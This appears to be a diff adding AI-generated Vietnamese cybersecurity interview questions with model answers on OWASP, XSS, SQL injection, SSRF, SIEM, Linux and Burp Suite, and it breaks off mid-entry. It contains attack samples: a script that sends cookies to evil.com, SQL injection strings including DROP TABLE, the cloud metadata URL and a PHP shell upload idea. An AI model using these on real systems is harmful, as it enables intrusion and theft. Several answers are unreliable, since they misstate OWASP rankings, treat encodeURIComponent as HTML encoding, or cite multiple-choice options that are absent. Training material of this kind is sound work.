@@ -1912,6 +1912,2631 @@
    "sources": [
     "AI"
    ]
+  },
+  {
+   "id": "seed-cyber-intern-te-60",
+   "track": "cyber",
+   "level": "Intern",
+   "kind": "technical",
+   "topic": "OWASP Top 10 & Application Security",
+   "tags": [
+    "OWASP",
+    "Vulnerability",
+    "Security"
+   ],
+   "question": "Trong OWASP Top 10 2021, mục nào được đánh giá là mức độ rủi ro cao nhất và lý do chính là gì?",
+   "sampleAnswer": "Mục A03:2021 - Injection thường xuyên gây ra lỗi nghiêm trọng vì nhiều ứng dụng không kiểm tra đầu vào. Mức độ rủi ro cao bởi nó có thể dẫn đến việc truy cập trái phép vào hệ thống, mất dữ liệu và làm gián đoạn dịch vụ. Tăng cường kiểm tra đầu vào, sử dụng prepared statements là cách hiệu quả nhất để giảm thiểu.",
+   "explanation": "Câu hỏi đánh giá mức độ hiểu biết về các mối đe dọa phổ biến trong OWASP Top 10. Cần phân tích rõ lý do chọn mục A03 và lý giải về nguy cơ thực tế.",
+   "keyPoints": [
+    "Hiểu rõ OWASP Top 10 2021",
+    "Phân tích mức độ rủi ro của từng mục",
+    "Liên hệ giữa rủi ro với nguyên nhân gây ra"
+   ],
+   "commonMistakes": [
+    "Trả lời nhầm vị trí trong danh sách OWASP",
+    "Không liên hệ được nguyên nhân cụ thể của mối đe dọa"
+   ],
+   "followups": [
+    "Bạn sẽ áp dụng giải pháp nào để giảm thiểu rủi ro injection trong một ứng dụng PHP?",
+    "So sánh cách kiểm soát đầu vào giữa các ngôn ngữ lập trình khác nhau như Java và Python?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-intern-te-61",
+   "track": "cyber",
+   "level": "Intern",
+   "kind": "technical",
+   "topic": "XSS Prevention and Mitigation",
+   "tags": [
+    "XSS",
+    "Security",
+    "Input Validation"
+   ],
+   "question": "Một ứng dụng web có chứa đoạn mã HTML như sau: `<script>alert(document.cookie)</script>`. Bạn sẽ dùng kỹ thuật nào để ngăn chặn XSS nếu không thể loại bỏ toàn bộ script tag?",
+   "sampleAnswer": "Các kỹ thuật như HTML encoding, Content Security Policy (CSP) và sử dụng các thư viện hỗ trợ escape output là hiệu quả. Ví dụ, trong JavaScript: `encodeURIComponent()` hoặc dùng trình xử lý phản hồi như OWASP Java Encoder. Nếu không thể loại bỏ tag, CSP với directive 'default-src' nên được áp dụng để hạn chế nguồn chạy script.",
+   "explanation": "Câu hỏi kiểm tra khả năng ứng dụng kỹ thuật bảo vệ thực tế khi không thể loại bỏ hoàn toàn input có nguy cơ.",
+   "keyPoints": [
+    "HTML encoding",
+    "Content Security Policy (CSP)",
+    "Phân tích đầu vào và đầu ra của script"
+   ],
+   "commonMistakes": [
+    "Sử dụng regex để filter tất cả các tag script thay vì dùng kỹ thuật chuyên nghiệp",
+    "Không hiểu rõ sự khác biệt giữa CSP và HTML encoding"
+   ],
+   "followups": [
+    "Bạn sẽ sử dụng CSP như thế nào để cho phép script từ domain cụ thể?",
+    "XSS có thể được sử dụng để đánh cắp cookie không? Nếu có, bạn sẽ dùng giải pháp gì?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-intern-te-62",
+   "track": "cyber",
+   "level": "Intern",
+   "kind": "technical",
+   "topic": "SIEM & SOC Operations",
+   "tags": [
+    "SIEM",
+    "SOC",
+    "Log Analysis"
+   ],
+   "question": "Trong một môi trường SIEM, bạn nhận thấy hàng loạt log `login attempt failed` từ địa chỉ IP duy nhất. Kỹ thuật nào sẽ giúp phân tích tình huống này và đưa ra hành động đúng đắn?",
+   "sampleAnswer": "Sử dụng correlation rule để liên kết các sự kiện và xác định xem IP đó có thể là một phần của cuộc tấn công brute-force hay không. Nếu thấy số lần truy cập tăng nhanh, nên kích hoạt cảnh báo hoặc block địa chỉ IP trong firewall. Ngoài ra, phân tích các log khác để kiểm tra xem có dấu hiệu login success nào hay không.",
+   "explanation": "Đánh giá khả năng phân tích log và phản ứng đúng đắn trước những hành vi đáng nghi ngờ trong môi trường SOC.",
+   "keyPoints": [
+    "Log correlation",
+    "Phân tích hành vi đáng ngờ",
+    "Phản ứng với sự kiện có rủi ro"
+   ],
+   "commonMistakes": [
+    "Chỉ dừng lại ở việc block IP mà không phân tích thêm",
+    "Không hiểu rõ vai trò của SIEM trong SOC"
+   ],
+   "followups": [
+    "Bạn sẽ thiết lập cảnh báo nào để nhận biết một cuộc tấn công brute-force thông qua SIEM?",
+    "Trong môi trường cloud, bạn có thể dùng công cụ gì để phân tích hành vi bất thường?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-intern-te-63",
+   "track": "cyber",
+   "level": "Intern",
+   "kind": "technical",
+   "topic": "Linux Security Hardening",
+   "tags": [
+    "Linux",
+    "Security",
+    "System Admin"
+   ],
+   "question": "Bạn đã phát hiện ra một file không bình thường nằm trong thư mục `/tmp`. Kỹ thuật nào sẽ giúp xác định nguồn gốc và hành vi của file đó?",
+   "sampleAnswer": "Sử dụng lệnh `ls -l`, `stat` để xem thời gian tạo, quyền truy cập. Dùng `lsof` hoặc `fuser` để kiểm tra process đang sử dụng file, hoặc sử dụng `strace` để theo dõi các hệ thống call của file. Ngoài ra, kiểm tra log `/var/log/auth.log` hoặc `/var/log/syslog` để xem ai đã tạo hoặc truy cập file đó.",
+   "explanation": "Đánh giá kỹ năng nhận diện và phân tích hành vi bất thường trong hệ điều hành Linux.",
+   "keyPoints": [
+    "Sử dụng lệnh `ls -l`, `stat`",
+    "Kiểm tra process sử dụng file với `lsof` hoặc `fuser`",
+    "Phân tích log hệ thống để hiểu nguồn gốc"
+   ],
+   "commonMistakes": [
+    "Chỉ dùng `ls` mà không phân tích chi tiết",
+    "Không kiểm tra hệ thống log sau khi phát hiện file lạ"
+   ],
+   "followups": [
+    "Bạn sẽ làm gì nếu thấy file này có quyền execute với root?",
+    "Bạn có thể sử dụng tool nào để giám sát và cảnh báo các file bất thường trên Linux?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-intern-te-64",
+   "track": "cyber",
+   "level": "Intern",
+   "kind": "technical",
+   "topic": "Burp Suite for Penetration Testing",
+   "tags": [
+    "Burp Suite",
+    "Penetration Testing",
+    "HTTP Proxy"
+   ],
+   "question": "Bạn muốn thử nghiệm một endpoint API với phương pháp kiểm tra SQL Injection, nhưng endpoint yêu cầu header `Authorization` hợp lệ. Bạn sẽ làm gì để tiếp cận?",
+   "sampleAnswer": "Dùng Burp Repeater hoặc Burp Intruder để điều chỉnh header trong request gửi đến endpoint. Nếu cần, có thể dùng Burp Collaborator để kiểm tra nếu có phản hồi từ server khi thực hiện SQLi. Có thể dùng Burp Suite để tạo một session hợp lệ, sau đó copy token vào header.",
+   "explanation": "Đánh giá kỹ năng sử dụng Burp Suite trong môi trường thực tế để thử nghiệm bảo mật API.",
+   "keyPoints": [
+    "Sử dụng Burp Repeater để chỉnh sửa request",
+    "Kiểm soát header Authorization trong các kiểm tra bảo mật",
+    "Phân tích phản hồi từ server"
+   ],
+   "commonMistakes": [
+    "Chỉ dùng Burp chỉ với việc gửi request đơn giản mà không chỉnh sửa header",
+    "Không hiểu cách xử lý session hoặc token trong API"
+   ],
+   "followups": [
+    "Bạn có thể kiểm tra xem API có sử dụng prepared statement không bằng cách nào?",
+    "Nếu bạn phát hiện một request có chứa string SQL, bạn sẽ thực hiện bước gì tiếp theo?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-intern-te-65",
+   "track": "cyber",
+   "level": "Intern",
+   "kind": "technical",
+   "topic": "SSRF Attack Mitigation",
+   "tags": [
+    "SSRF",
+    "Security",
+    "Network"
+   ],
+   "question": "Bạn phát hiện một request đến endpoint `http://169.254.169.254/latest/meta-data/`. Đây là dấu hiệu của SSRF. Bạn sẽ kiểm tra gì để xác định xem request đến từ đâu?",
+   "sampleAnswer": "Kiểm tra log của ứng dụng hoặc reverse proxy để thấy IP client và header `X-Forwarded-For` hoặc `X-Real-IP`. Phân tích request có chứa các tham số như `url`, `endpoint`, hoặc `redirect` không. Nếu có thể, sử dụng firewall hoặc WAF để chặn IP private range.",
+   "explanation": "Câu hỏi kiểm tra khả năng nhận diện và phân tích lỗ hổng SSRF trong môi trường thực tế.",
+   "keyPoints": [
+    "Phân tích các header và IP nguồn",
+    "Kiểm tra log ứng dụng của request gốc",
+    "Thiết lập chặn hoặc filter IP private range"
+   ],
+   "commonMistakes": [
+    "Chỉ dùng WAF để chặn mà không kiểm tra source request",
+    "Không liên hệ được SSRF với metadata service (AWS, GCP...)"
+   ],
+   "followups": [
+    "Bạn sẽ thiết lập WAF rule nào để ngăn chặn các SSRF attack trên địa chỉ IP private?",
+    "Nếu bạn thấy nhiều request từ một client đến endpoint như vậy, bạn có thể dùng công cụ gì để phân tích hành vi đó?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-intern-sc-66",
+   "track": "cyber",
+   "level": "Intern",
+   "kind": "scenario",
+   "topic": "OWASP Top 10 và thực hành bảo mật",
+   "tags": [
+    "OWASP",
+    "security",
+    "vulnerability",
+    "webapp"
+   ],
+   "question": "Bạn đang phân tích một ứng dụng web với các endpoint không xác thực đầu vào và cho phép truyền tham số qua URL. Một trong những endpoint có cấu trúc: `/api/search?query=test`. Bạn phát hiện ra rằng khi truy cập `/api/search?query=1; DROP TABLE users; --`, hệ thống trả về lỗi Unexpected Error. Điều này gợi ý bạn về sự tồn tại của lỗ hổng nào và bạn sẽ thực hiện bước gì tiếp theo?",
+   "sampleAnswer": "Điều này cho thấy có thể xảy ra SQL Injection. Bước tiếp theo là kiểm tra xem input có bị filter hay escape hay không, sau đó xác định dữ liệu trả về có lộ thông tin hay không. Nếu có thể kiểm tra thông tin DB, bạn cần đánh giá xem có thể truy cập các bảng khác hay không.",
+   "explanation": "Câu hỏi kiểm tra khả năng phân tích và đánh giá lỗ hổng dựa trên hành vi ứng dụng. Việc nhận diện SQLI từ đầu vào và cấu trúc URL là kỹ năng cơ bản trong bảo mật web, đặc biệt khi kiểm thử OWASP Top 10.",
+   "keyPoints": [
+    "Phân tích đầu vào không xác thực",
+    "Nhận diện dấu hiệu của SQL Injection",
+    "Xác định hành vi lỗi hệ thống",
+    "Kỹ thuật bước tiếp theo để đánh giá mức độ rủi ro"
+   ],
+   "commonMistakes": [
+    "Không phân biệt được giữa các loại lỗ hổng (SQL, XSS, etc.)",
+    "Chỉ dựa vào thông tin lỗi mà không kiểm tra kỹ hơn",
+    "Đánh giá không đủ sâu nếu không thử nghiệm thêm"
+   ],
+   "followups": [
+    "Bạn sẽ dùng công cụ nào để kiểm tra SQL Injection một cách hiệu quả?",
+    "Làm thế nào để phân tích kết quả trả về để xác định được DB có thể bị truy cập?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-intern-sc-67",
+   "track": "cyber",
+   "level": "Intern",
+   "kind": "scenario",
+   "topic": "XSS và kỹ thuật bảo vệ",
+   "tags": [
+    "XSS",
+    "security",
+    "frontend",
+    "webapp"
+   ],
+   "question": "Một ứng dụng cho phép người dùng gửi bình luận với nội dung có thể chứa HTML. Trong trường hợp người dùng nhập vào: `<script>document.location='http://evil.com/cookie?' + document.cookie</script>`, bạn nhận thấy có thể xảy ra XSS Stored. Bạn đã áp dụng kỹ thuật nào để ngăn chặn điều đó?",
+   "sampleAnswer": "Để ngăn XSS Stored, tôi sẽ sử dụng kỹ thuật escape HTML và implement Content Security Policy (CSP). Ngoài ra, kiểm tra input tại server-side để đảm bảo không có tag script hoặc các mã độc được chèn vào.",
+   "explanation": "Câu hỏi đánh giá khả năng phòng thủ trước XSS Stored và hiểu biết về các kỹ thuật như escape, CSP, và xử lý đầu vào ở backend.",
+   "keyPoints": [
+    "Nhận diện XSS Stored từ comment",
+    "Phòng chống bằng cách escape HTML",
+    "Áp dụng CSP và kiểm tra input từ backend"
+   ],
+   "commonMistakes": [
+    "Chỉ dùng filter frontend mà không kiểm tra ở server",
+    "Không xử lý input đầy đủ, dẫn đến XSS vẫn tồn tại",
+    "Sử dụng kỹ thuật không hiệu quả hoặc thiếu tính nhất quán"
+   ],
+   "followups": [
+    "Bạn có thể mô tả cách thiết lập CSP để ngăn script không được phép chạy?",
+    "Có phương pháp nào khác ngoài escape để xử lý XSS nếu bạn không muốn dùng CSP?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-intern-sc-68",
+   "track": "cyber",
+   "level": "Intern",
+   "kind": "scenario",
+   "topic": "SSRF và kiểm tra truy cập nội bộ",
+   "tags": [
+    "SSRF",
+    "security",
+    "network",
+    "vulnerability"
+   ],
+   "question": "Một endpoint của hệ thống nhận đầu vào từ người dùng để tải hình ảnh, với URL được truyền qua parameter. Khi người dùng gửi request đến `/api/image?url=http://169.254.169.254/latest/meta-data/`, bạn nhận thấy rằng hệ thống có thể truy cập địa chỉ nội bộ. Bạn sẽ xử lý tình huống này như thế nào?",
+   "sampleAnswer": "Tôi sẽ chặn các request trỏ đến địa chỉ nội bộ (private IP) và thêm kiểm tra IP vào whitelist. Đồng thời, cấu hình proxy hạn chế kết nối ra ngoài nếu không cần thiết.",
+   "explanation": "Tình huống này đánh giá khả năng xử lý SSRF trong mạng nội bộ, bao gồm cách xác định địa chỉ nội bộ, cách kiểm soát truy cập và ngăn chặn sự truy cập sai trái.",
+   "keyPoints": [
+    "Xác định SSRF từ đầu vào URL",
+    "Kiểm tra địa chỉ IP nội bộ",
+    "Áp dụng proxy hoặc whitelist để kiểm soát mạng"
+   ],
+   "commonMistakes": [
+    "Không nhận diện đúng địa chỉ private IP",
+    "Không áp dụng một lớp kiểm soát truy cập",
+    "Chỉ chặn một số địa chỉ mà không có hệ thống"
+   ],
+   "followups": [
+    "Bạn có thể cho biết các địa chỉ IP riêng biệt nào cần được kiểm soát để tránh SSRF?",
+    "Làm thế nào để kiểm tra nếu một request có thể truy cập vào địa chỉ nội bộ?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-intern-sc-69",
+   "track": "cyber",
+   "level": "Intern",
+   "kind": "scenario",
+   "topic": "SOC và phân tích log trong SIEM",
+   "tags": [
+    "SIEM",
+    "security",
+    "log analysis",
+    "SOC"
+   ],
+   "question": "Trong một hệ thống SIEM, bạn nhận thấy hàng loạt log login failed từ cùng một địa chỉ IP mà không có hành động gì khác. Bạn sẽ thực hiện bước nào để xác định xem địa chỉ đó có thể là bị tấn công hay không?",
+   "sampleAnswer": "Tôi sẽ phân tích các log chi tiết hơn để xác định có pattern hay không, kiểm tra thời gian các request, và xem có bị brute-force hay không. Sau đó tạo rule cảnh báo nếu có pattern nguy hiểm.",
+   "explanation": "Đánh giá khả năng phân tích log trong SIEM, nhận diện hành vi bất thường như brute force và cách xử lý để ngăn chặn rủi ro.",
+   "keyPoints": [
+    "Phân tích mẫu log để biết nguyên nhân",
+    "Xác định hành vi brute-force hoặc tấn công lặp lại",
+    "Sử dụng rule báo động để ngăn chặn"
+   ],
+   "commonMistakes": [
+    "Không phân tích kỹ các log",
+    "Chỉ dừng lại ở cảnh báo đầu tiên mà không kiểm tra thêm",
+    "Không áp dụng xử lý theo IP cụ thể"
+   ],
+   "followups": [
+    "Làm thế nào để thiết lập rule tự động block địa chỉ IP nếu có nhiều request thất bại?",
+    "Bạn sẽ sử dụng các công cụ nào trong SIEM để phân tích mẫu hành vi?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-intern-sc-70",
+   "track": "cyber",
+   "level": "Intern",
+   "kind": "scenario",
+   "topic": "Linux - kiểm tra file và process",
+   "tags": [
+    "linux",
+    "security",
+    "file system",
+    "process"
+   ],
+   "question": "Trong thư mục `/tmp` có một file tên là `backup.sh`, bạn phát hiện file này không thuộc về bất kỳ ứng dụng nào đang chạy. Bạn sẽ làm gì để tìm hiểu nguồn gốc và hành vi của file này?",
+   "sampleAnswer": "Tôi sẽ kiểm tra thông tin file (owner, permission), sử dụng lệnh `lsof` để xem process nào đang dùng nó, sau đó phân tích nội dung script và xem có thể là file độc hại hay không.",
+   "explanation": "Câu hỏi kiểm tra kỹ năng phân tích an toàn hệ thống trên Linux, đặc biệt là khi phát hiện file lạ trong thư mục tạm thời – điều này thường liên quan đến các lỗ hổng hoặc tấn công hệ thống.",
+   "keyPoints": [
+    "Kiểm tra thông tin quyền và chủ sở hữu file",
+    "Sử dụng `lsof` để kiểm tra quá trình đang dùng file",
+    "Phân tích hành vi và nội dung của script"
+   ],
+   "commonMistakes": [
+    "Không sử dụng `ls -l` hay các công cụ phân tích file",
+    "Chỉ xem nội dung script mà không kiểm tra hành vi thực tế",
+    "Không đánh giá rủi ro từ file lạ"
+   ],
+   "followups": [
+    "Bạn sẽ làm gì nếu phát hiện file có quyền thực thi nhưng không thuộc về bất kỳ user nào?",
+    "Làm cách nào để ngăn chặn việc tạo file trong `/tmp` không được kiểm soát?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-intern-sc-71",
+   "track": "cyber",
+   "level": "Intern",
+   "kind": "scenario",
+   "topic": "Burp Suite - kiểm tra bảo mật web",
+   "tags": [
+    "Burp Suite",
+    "security",
+    "web testing",
+    "penetration"
+   ],
+   "question": "Bạn đang test một ứng dụng web với feature upload file. Trong khi dùng Burp Suite, bạn thấy request có chứa `Content-Type: image/jpeg` nhưng nội dung là mã nguồn PHP. Bạn sẽ làm gì để kiểm tra xem hệ thống có thể thực thi file đó hay không?",
+   "sampleAnswer": "Tôi sẽ thử upload file shell và kiểm tra xem nó có được lưu trong thư mục nào không. Nếu có, tôi sẽ dùng Burp Suite để chỉnh sửa request và thử gọi file đó để xác minh khả năng thực thi.",
+   "explanation": "Đánh giá kỹ năng sử dụng Burp Suite trong kiểm thử web, đặc biệt là cách phát hiện và kiểm tra các lỗi upload không kiểm soát.",
+   "keyPoints": [
+    "Phát hiện đầu vào không kiểm tra đúng loại file",
+    "Kiểm tra cách hệ thống xử lý file tải lên",
+    "Sử dụng Burp để chỉnh sửa request và xác minh tính khả thi"
+   ],
+   "commonMistakes": [
+    "Không chú ý đến header Content-Type",
+    "Không kiểm tra thư mục lưu file sau upload",
+    "Chỉ thử upload đơn giản mà không kiểm tra hành vi"
+   ],
+   "followups": [
+    "Nếu bạn phát hiện file có thể thực thi, bạn sẽ làm gì để ngăn chặn?",
+    "Bạn có thể mô tả cách sử dụng Burp để kiểm tra file PHP hoặc shell không?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-fresher-te-72",
+   "track": "cyber",
+   "level": "Fresher",
+   "kind": "technical",
+   "topic": "OWASP Top 10",
+   "tags": [
+    "OWASP",
+    "vulnerability",
+    "security",
+    "web"
+   ],
+   "question": "Bạn đang phân tích một ứng dụng web và phát hiện ra rằng ứng dụng không xác thực lại token CSRF khi thực hiện các thay đổi trạng thái. Điều này có thể dẫn đến lỗ hổng nào trong OWASP Top 10?",
+   "sampleAnswer": "Đáp án đúng là A01:2021 - Broken Access Control. Việc không xác thực CSRF token cho phép kẻ tấn công thực hiện hành động thay đổi trạng thái mà không có sự cho phép của người dùng, điều này thuộc phạm vi của Broken Access Control trong OWASP.",
+   "explanation": "Đây là một câu hỏi kiểm tra hiểu biết về OWASP Top 10 và cách các lỗ hổng web liên quan đến các danh mục bảo mật cụ thể. Việc đánh giá đúng loại lỗi là rất quan trọng để đưa ra biện pháp phòng ngừa phù hợp.",
+   "keyPoints": [
+    "CSRF là một dạng lỗi liên quan đến kiểm soát truy cập",
+    "OWASP A01:2021 bao gồm các lỗ hổng Broken Access Control",
+    "Token CSRF cần được xác thực khi yêu cầu thay đổi trạng thái",
+    "Các lỗi truy cập không đúng quyền có thể dẫn đến mất kiểm soát hệ thống"
+   ],
+   "commonMistakes": [
+    "Gộp lỗi CSRF vào nhóm Injection hoặc Insecure Design",
+    "Không hiểu rõ mối liên hệ giữa CSRF và Access Control",
+    "Chọn đáp án khác vì không phân tích kỹ cấu trúc yêu cầu lỗi"
+   ],
+   "followups": [
+    "Bạn sẽ kiểm tra và ngăn chặn lỗ hổng này trong quy trình phát triển?",
+    "Có cách nào để tự động hóa kiểm tra CSRF token trong các ứng dụng web?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-fresher-te-73",
+   "track": "cyber",
+   "level": "Fresher",
+   "kind": "technical",
+   "topic": "SQL Injection",
+   "tags": [
+    "SQL",
+    "injection",
+    "pentest",
+    "security"
+   ],
+   "question": "Trong một hệ thống có sử dụng PHP và MySQL, bạn phát hiện rằng ứng dụng không xử lý đầu vào từ người dùng trước khi đưa vào câu lệnh SQL. Kỹ thuật nào sau đây là cách hiệu quả nhất để kiểm tra xem ứng dụng có bị lỗ hổng SQL Injection hay không?",
+   "sampleAnswer": "Đáp án đúng là A. Payload `' OR '1'='1` là một kỹ thuật phổ biến nhằm kiểm tra SQL injection. Nếu ứng dụng không xử lý đầu vào, thì lệnh SQL sẽ trở thành `SELECT * FROM users WHERE username = 'admin' OR '1'='1'`, khiến nó trả về toàn bộ dữ liệu người dùng.",
+   "explanation": "Payload đơn giản nhưng hiệu quả này giúp xác định xem ứng dụng có bị lỗ hổng SQL Injection hay không. Đây là kỹ thuật tiêu chuẩn trong quá trình kiểm tra bảo mật web.",
+   "keyPoints": [
+    "Payload `' OR '1'='1` được dùng để test SQL injection",
+    "Lỗ hổng SQL Injection xảy ra khi đầu vào không được xử lý trước khi đưa vào câu lệnh SQL",
+    "Kỹ thuật đơn giản nhưng rất hiệu quả trong quá trình pentest",
+    "Cần kiểm tra các đầu vào từ người dùng như form, URL, headers"
+   ],
+   "commonMistakes": [
+    "Chọn payload phức tạp hơn khi đơn giản là đủ",
+    "Không thử payload trước khi thực hiện thử nghiệm",
+    "Chọn phương pháp test không phù hợp với hệ thống ứng dụng"
+   ],
+   "followups": [
+    "Bạn sẽ sử dụng tool nào để tự động hóa việc test lỗ hổng này?",
+    "Trong trường hợp bạn thấy kết quả trả về có cấu trúc rõ ràng, bạn sẽ tiến hành gì tiếp theo?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-fresher-te-74",
+   "track": "cyber",
+   "level": "Fresher",
+   "kind": "technical",
+   "topic": "XSS",
+   "tags": [
+    "XSS",
+    "web",
+    "security",
+    "client-side"
+   ],
+   "question": "Một ứng dụng web cho phép người dùng nhập tiêu đề bài viết bằng HTML. Người dùng có thể thêm đoạn mã `<script>alert(1)</script>` vào tiêu đề. Điều gì sẽ xảy ra nếu không kiểm tra và loại bỏ nội dung này?",
+   "sampleAnswer": "Đáp án đúng là B. Khi nội dung không được xử lý trước, script có thể được thực thi trên trình duyệt của người dùng khác và dẫn đến việc đánh cắp cookie hoặc thực hiện hành động trái phép.",
+   "explanation": "Đây là một ví dụ điển hình của XSS (Cross-Site Scripting). Nếu đầu vào không được filter hoặc escape, attacker có thể khai thác để chạy script trong trình duyệt của nạn nhân.",
+   "keyPoints": [
+    "XSS xảy ra khi đầu vào người dùng không được xử lý",
+    "Script có thể được thực thi trên trình duyệt của người dùng khác",
+    "Cookie và thông tin cá nhân có thể bị đánh cắp",
+    "Cần escape hoặc filter đầu vào trước khi in ra HTML"
+   ],
+   "commonMistakes": [
+    "Cho rằng XSS chỉ ảnh hưởng đến máy chủ",
+    "Không hiểu rõ khái niệm XSS và không phân biệt với SQL Injection",
+    "Xem XSS như lỗi không nghiêm trọng"
+   ],
+   "followups": [
+    "Bạn sẽ sử dụng kỹ thuật nào để ngăn chặn XSS?",
+    "Có cách nào để kiểm tra một ứng dụng có bị XSS hay không bằng Burp Suite?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-fresher-te-75",
+   "track": "cyber",
+   "level": "Fresher",
+   "kind": "technical",
+   "topic": "SSRF",
+   "tags": [
+    "SSRF",
+    "network",
+    "security",
+    "web"
+   ],
+   "question": "Trong một hệ thống web, bạn phát hiện một endpoint nhận URL từ người dùng và sử dụng để tải dữ liệu. Nếu endpoint không kiểm tra đầu vào và gửi yêu cầu HTTP đến `http://169.254.169.254/latest/meta-data/`, điều gì có thể xảy ra?",
+   "sampleAnswer": "Đáp án đúng là B. Đây là một dấu hiệu của SSRF (Server-Side Request Forgery). Khi endpoint không kiểm tra đầu vào, attacker có thể đưa URL nội bộ vào để truy cập metadata của EC2 instance.",
+   "explanation": "SSRF xảy ra khi ứng dụng không kiểm soát được request gửi từ server đến các địa chỉ nội bộ, rất thường thấy trong môi trường Cloud.",
+   "keyPoints": [
+    "SSRF cho phép kẻ tấn công gửi request đến các địa chỉ nội bộ",
+    "EC2 metadata service có thể bị truy cập nếu không được kiểm tra đầu vào",
+    "Địa chỉ `169.254.169.254` là địa chỉ đặc biệt trong AWS",
+    "Cần hạn chế và validate tất cả URL đầu vào từ người dùng"
+   ],
+   "commonMistakes": [
+    "Chưa hiểu rõ các service nội bộ mà attacker có thể truy cập",
+    "Không kiểm tra địa chỉ URL trước khi sử dụng",
+    "Xem SSRF là lỗi không nghiêm trọng hoặc khó gây hại"
+   ],
+   "followups": [
+    "Bạn sẽ áp dụng biện pháp nào để bảo vệ khỏi SSRF?",
+    "Có cách nào để phát hiện SSRF trong hệ thống mà không cần tấn công thử?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-fresher-te-76",
+   "track": "cyber",
+   "level": "Fresher",
+   "kind": "technical",
+   "topic": "SIEM & SOC",
+   "tags": [
+    "SIEM",
+    "SOC",
+    "monitoring",
+    "security"
+   ],
+   "question": "Trong một môi trường SIEM, bạn nhận được cảnh báo về một lượng lớn các request HTTP đến endpoint `/login` với mật khẩu bị thay đổi từ `null` sang giá trị ngẫu nhiên. Điều gì có thể gợi ý rằng đây là hành vi của một kẻ tấn công?",
+   "sampleAnswer": "Đáp án đúng là A. Nếu các yêu cầu đến từ cùng một IP với mật khẩu thay đổi bất thường, có thể là hành vi brute-force hoặc exploit có kiểm soát.",
+   "explanation": "Các request từ cùng một IP với lượng lớn yêu cầu login là dấu hiệu điển hình của brute-force attack, nên cần được phân tích kỹ lưỡng trong hệ thống SIEM.",
+   "keyPoints": [
+    "SIEM cảnh báo các hoạt động bất thường",
+    "Brute-force attack thường dùng một IP cố định để gửi nhiều request",
+    "Cần phân tích các pattern để xác định hành vi đáng ngờ",
+    "Quản lý IP và các yêu cầu liên quan đến login là phần quan trọng trong SOC"
+   ],
+   "commonMistakes": [
+    "Chưa hiểu rõ các pattern của brute-force attack",
+    "Không chú ý đến địa chỉ nguồn của log request",
+    "Xem các cảnh báo SIEM như lỗi thông thường"
+   ],
+   "followups": [
+    "Bạn sẽ sử dụng công cụ nào để phân tích lượng request này?",
+    "Có chiến lược nào để chặn IP bị nghi ngờ trong hệ thống SIEM?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-fresher-te-77",
+   "track": "cyber",
+   "level": "Fresher",
+   "kind": "technical",
+   "topic": "Linux",
+   "tags": [
+    "Linux",
+    "security",
+    "command-line",
+    "shell"
+   ],
+   "question": "Trong một máy chủ Linux, bạn phát hiện file `/tmp/backup.sh` có quyền thực thi (rwxr-xr-x) và không thuộc bất kỳ ứng dụng nào đang chạy. Bạn sẽ kiểm tra điều gì đầu tiên để xác định xem nó có thể gây hại hay không?",
+   "sampleAnswer": "Đáp án đúng là A. Nội dung file là bước đầu tiên để xác định xem file có chứa mã độc hay không, trước khi đưa ra hành động bảo vệ.",
+   "explanation": "Trước khi thực hiện bất kỳ hành động nào, bạn cần phân tích nội dung file để kiểm tra mã độc hoặc script độc hại.",
+   "keyPoints": [
+    "Phân tích nội dung file là bước đầu tiên khi phát hiện file lạ",
+    "Không nên tự ý xóa file nếu chưa xác định rõ mục đích",
+    "Kiểm tra quyền thực thi và nguồn gốc file trước khi hành động",
+    "Nên phân tích thêm các log liên quan đến file này"
+   ],
+   "commonMistakes": [
+    "Xóa file trực tiếp mà không kiểm tra nội dung",
+    "Không biết cách phân tích mã độc trong file shell script",
+    "Giả định file là nguy hiểm mà chưa kiểm chứng"
+   ],
+   "followups": [
+    "Bạn sẽ kiểm tra log nào trong Linux để xác định file được tạo bởi ai?",
+    "Có công cụ gì để tự động cảnh báo khi file bất thường xuất hiện?"
+   ],
+   "sources": [
+    "AI"
+   ]
+  },
+  {
+   "id": "seed-cyber-fresher-sc-78",
+   "track": "cyber",
+   "level": "Fresher",
+   "kind": "scenario",
+   "topic": "OWASP Top 10 & Vulnerability Assessment",
+   "tags": [
+    "OWASP",
+    "vulnerability",
+    "security assessment",
+    "web app"
+   ],
+   "question": "Bạn đang thực hiện kiểm tra bảo mật cho một ứng dụng web thuộc nhóm tài chính. Trong quá trình phân tích, bạn phát hiện endpoint `/api/user/profile` trả về thông tin nhạy cảm như email, số tài khoản mà không có xác thực hay phân quyền. Bạn sẽ xử lý tình huống này như thế nào, và bạn cần kiểm tra thêm điều gì để đảm bảo rằng endpoint đó không bị tấn công dưới dạng OWASP Top 10?",
+   "sampleAnswer": "Đầu tiên sẽ xác định xem endpoint này có yêu cầu xác thực không, nếu không thì cần thêm kiểm tra JWT hoặc session. Tiếp theo, kiểm tra xem có headers như Authorization hay API Key được sử dụng không. Sau đó, kiểm tra log để tìm các yêu cầu từ IP lạ hoặc từ các user không được cấp quyền truy cập. Cuối cùng, phân tích lại logic của ứng dụng để đảm bảo thông tin nhạy cảm không bị lộ dưới dạng JSON response.",
